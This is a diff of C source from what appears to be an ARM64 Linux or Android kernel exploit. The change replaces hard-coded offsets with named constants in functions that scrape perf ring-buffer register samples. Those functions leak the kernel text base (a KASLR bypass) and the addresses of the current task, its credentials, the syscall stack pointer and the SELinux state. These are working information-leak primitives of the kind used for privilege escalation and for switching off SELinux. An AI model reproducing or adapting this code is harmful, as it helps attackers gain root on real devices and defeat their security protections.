@@ -64,7 +64,7 @@ uint64_t leak_text(void) {
     tail += h.size;
   }
   munmap(m, map_size); close(fd);
-  uint64_t res = min == UINT64_MAX ? 0 : (min & ~UINT64_C(0x1fffff)) + 0x80000;
+  uint64_t res = min == UINT64_MAX ? 0 : (min & ~TEXT_BASE_ALIGN_MASK) + TEXT_BASE_OFFSET;
   if (res) pr_info("Text base derived: 0x%016llx\n", (unsigned long long)res);
   return res;
 }
@@ -122,9 +122,9 @@ uint64_t leak_task_from_status(const char *status_path, uint64_t *cred_out) {
       uint64_t nr = ring_u64(ring, size, pos); pos += 8 + nr * 8;
       uint64_t abi = ring_u64(ring, size, pos); pos += 8;
       uint64_t state = runtime_text + OFF_TASK_STATE;
-      if (abi && ip >= state && ip < state + 0x720 &&
+      if (abi && ip >= state && ip < state + LEAK_TASK_WIN_END &&
           pos + ARM64_REG_COUNT * 8 <= tail + h.size) {
-        unsigned task_reg = ip <= state + 0x24 ? 3 : 26;
+        unsigned task_reg = ip <= state + LEAK_TASK_REG_SPLIT ? 3 : 26;
         uint64_t task = ring_u64(ring, size, pos + task_reg * 8);
         if (task >= UINT64_C(0xffffff8000000000) &&
             task < UINT64_C(0xffffffc000000000) && !(task & 7)) {
@@ -134,7 +134,7 @@ uint64_t leak_task_from_status(const char *status_path, uint64_t *cred_out) {
           if (slot < 16) { candidates[slot] = task; counts[slot]++; }
         }
       }
-      if (abi && ip >= state + 0x94 && ip < state + 0x350 &&
+      if (abi && ip >= state + LEAK_CRED_WIN_START && ip < state + LEAK_CRED_WIN_END &&
           pos + ARM64_REG_COUNT * 8 <= tail + h.size) {
         uint64_t cred = ring_u64(ring, size, pos + 20 * 8);
         if (cred >= UINT64_C(0xffffff8000000000) &&
@@ -203,10 +203,10 @@ uint64_t leak_syscall_sp(void) {
       pos += 16;
       uint64_t nr = ring_u64(ring, size, pos); pos += 8 + nr * 8;
       uint64_t abi = ring_u64(ring, size, pos); pos += 8;
-      if (abi && ip >= fun + 0x80 && ip < fun + 0x380 &&
+      if (abi && ip >= fun + LEAK_WAITER_WIN_START && ip < fun + LEAK_WAITER_WIN_END &&
           pos + ARM64_REG_COUNT * 8 <= tail + h.size) {
         uint64_t sp = ring_u64(ring, size, pos + 31 * 8);
-        uint64_t syscall_sp = sp + 0x230;
+        uint64_t syscall_sp = sp + LEAK_WAITER_SP_OFF;
         unsigned slot;
         for (slot = 0; slot < 16 && candidates[slot] &&
              candidates[slot] != syscall_sp; slot++);
@@ -277,10 +277,10 @@ uint64_t leak_selinux_state(void) {
       pos += 16;
       uint64_t nr = ring_u64(ring, size, pos); pos += 8 + nr * 8;
       uint64_t abi = ring_u64(ring, size, pos); pos += 8;
-      if (abi && ip >= fun + 0x54 && ip <= fun + 0x5c &&
+      if (abi && ip >= fun + LEAK_SELINUX_WIN_START && ip <= fun + LEAK_SELINUX_WIN_END &&
           pos + ARM64_REG_COUNT * 8 <= tail + h.size) {
         uint64_t state = ring_u64(ring, size, pos + 8 * 8);
-        if (state >= UINT64_C(0xffffffc000000000) && !(state & 0xfff)) {
+        if (state >= UINT64_C(0xffffffc000000000) && !(state & LEAK_PAGE_MASK)) {
           unsigned slot;
           for (slot = 0; slot < 16 && candidates[slot] &&
                candidates[slot] != state; slot++);
